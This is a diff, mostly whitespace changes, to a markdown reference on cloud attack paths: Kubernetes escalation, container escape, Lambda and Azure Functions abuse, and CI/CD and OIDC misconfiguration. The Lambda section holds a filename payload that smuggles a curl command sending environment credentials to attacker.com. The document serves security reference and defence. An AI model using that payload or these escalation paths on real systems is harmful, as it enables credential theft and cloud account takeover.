@@ -2,7 +2,6 @@
 
 ## Table of Contents
 
-
 1. [Kubernetes (EKS/AKS/GKE) Escalation](#kubernetes)
 2. [Container Escape Techniques](#container-escape)
 3. [Serverless Abuse (Lambda/Functions)](#serverless)
@@ -13,7 +12,6 @@
 ## Kubernetes (EKS/AKS/GKE) Escalation
 
 ### Pod-to-Cloud Escalation — Four Stages
-
 
 1. **Pod compromise** — App vulnerability, SSRF, RCE, deserialization
 2. **Container escape** — Privileged pod, hostPID, hostPath, kernel exploit
@@ -104,7 +102,6 @@ AWS's own hot patch for Log4Shell introduced container escape vulnerability. The
 
 ### General Container Escape Vectors
 
-
 - Privileged containers → `/dev` device access → host filesystem
 - Docker socket mount → create privileged container → escape
 - `hostPID` namespace → `/proc/<host-pid>/root` → host filesystem
@@ -183,16 +180,21 @@ input injection if event data reaches shell execution or deserialization without
 **Vector 3: Layer Poisoning** — `lambda:UpdateFunctionConfiguration` → add malicious Layer that persists across code updates. Layers modify the runtime environment (intercept calls, exfil creds). Backdoor survives function redeployment.
 
 ### Lambda Event Injection
+
 Functions processing untrusted input (S3 events, API Gateway params, SQS messages) are vulnerable to injection:
+
 - Filename: `Order.png;curl https://attacker.com?$(env|base64)` → extracts `AWS_ACCESS_KEY_ID`, `AWS_SECRET_ACCESS_KEY`, `AWS_SESSION_TOKEN`
 - API parameter → command injection if input reaches shell execution
 - Deserialization → RCE if function deserializes untrusted data
 
 ### Lambda Environment Variable Exposure
+
 `lambda:GetFunction` or `lambda:GetFunctionConfiguration` returns environment variables including any hardcoded secrets, database connection strings, API keys stored there.
 
 ### Azure Functions Abuse
+
 Similar patterns to Lambda:
+
 - `Microsoft.Web/sites/publishxml/action` → get publish credentials → deploy arbitrary code
 - Function App with MI → steal MI token from within function context
 - Timer trigger functions → scheduled persistence mechanism
@@ -203,9 +205,11 @@ Similar patterns to Lambda:
 ## CI/CD Pipeline Exploitation
 
 ### GitHub Actions OIDC Misconfiguration — The #1 CI/CD-to-Cloud Vector
+
 Organizations configuring IAM trust policies checking only `aud` (audience) but not `sub` (subject) allow **any GitHub repository** to assume the target role.
 
 **Vulnerable trust policy pattern:**
+
 ```json
 {
   "Condition": {
@@ -215,14 +219,17 @@ Organizations configuring IAM trust policies checking only `aud` (audience) but 
   }
 }
 ```
+
 Missing `sub` condition means ANY GitHub workflow in ANY repository can assume this role.
 
 **Preconditions for OIDC exploitation:**
+
 - **Requires:** Active OIDC provider trust in the target account. Attacker must generate a valid JWT from the trusted provider (e.g., any GitHub repo if only `aud` is checked).
 - **Blocked if:** (1) `sub` claim validated with specific repo+branch. (2) RCP restricts resource access from federated principals. (3) SCP limits what the assumed role can do.
 - **Assumptions:** OIDC trust exists with audience-only check. Attacker has access to generate JWTs from the provider.
 
 **Secure pattern requires:**
+
 ```json
 {
   "StringLike": {
@@ -244,18 +251,21 @@ Missing `sub` condition means ANY GitHub workflow in ANY repository can assume t
 **Service Connections — The Crown Jewels:**
 ADO Service Connections store credentials for Azure subscriptions, AWS accounts, GitHub, Docker
 registries, K8s clusters, and more. Exploitation paths:
+
 - `Endpoint Administrators` group → create/modify service connections → credential injection
 - Pipeline with service connection access → extract credentials at runtime via `$(serviceConnection.token)`
 - Service Connections using Contributor/Owner on Azure subscriptions → full cloud takeover from pipeline
 - Workload Identity Federation connections (secretless) → check if subject constraints are loose
 
 **Variable Groups & Secret Variables:**
+
 - Variable groups linked to Azure Key Vault → pipeline access = Key Vault secret access
 - Secret variables accessible to any pipeline in the project unless restricted
 - `$(System.AccessToken)` → OAuth token with pipeline's identity → enumerate/modify ADO resources
 - Library security: by default ALL pipelines can access ALL variable groups in a project
 
 **Agent Pools — Self-Hosted Attack Surface:**
+
 - Self-hosted agents run on customer infrastructure with persistent storage between jobs
 - Agents retain workspace data (source code, secrets, build artifacts) across pipeline runs
 - Compromise one agent → access all repos/secrets from all pipelines using that pool
@@ -263,6 +273,7 @@ registries, K8s clusters, and more. Exploitation paths:
 - Default agent capabilities expose OS, tools, network access to pipelines
 
 **YAML Pipeline Injection Patterns:**
+
 - Fork-based injection: PR from fork triggers pipeline → if `pr:` trigger includes forks without
   `requireChangedPaths`, attacker code executes with pipeline permissions
 - Template injection: `${{ }}` compile-time expressions can access pipeline variables before
@@ -279,15 +290,18 @@ cloud resources. If SC has Owner role → create new SPs, modify RBAC, deploy re
 Key Vault. This is the most common ADO-to-Azure attack path in enterprise environments.
 
 ### CodeBuild Supply Chain (Wiz, 2025-2026)
+
 Misconfiguration in CodeBuild that could enable supply chain attacks via malicious pull requests injecting backdoors into AWS SDK builds. Described as potentially "bigger than SolarWinds." Fixed by AWS September 2025.
 
 ### General CI/CD Attack Patterns
+
 - **Secret extraction:** Most CI/CD systems expose secrets as environment variables → command injection or debug output leaks them
 - **Pipeline injection:** Modify pipeline YAML in source repo → runs with pipeline's service account
 - **Artifact poisoning:** Inject into build outputs consumed by downstream services
 - **Runner/agent compromise:** Self-hosted runners often have excessive permissions and poor isolation
 
 ### Supply Chain Attack Trends (2025-2026)
+
 - `tj-actions/changed-files` GitHub Action compromise
 - Nx build system attack (`s1ngularity`)
 - Shai-Hulud npm campaigns (25,000+ malicious repos)
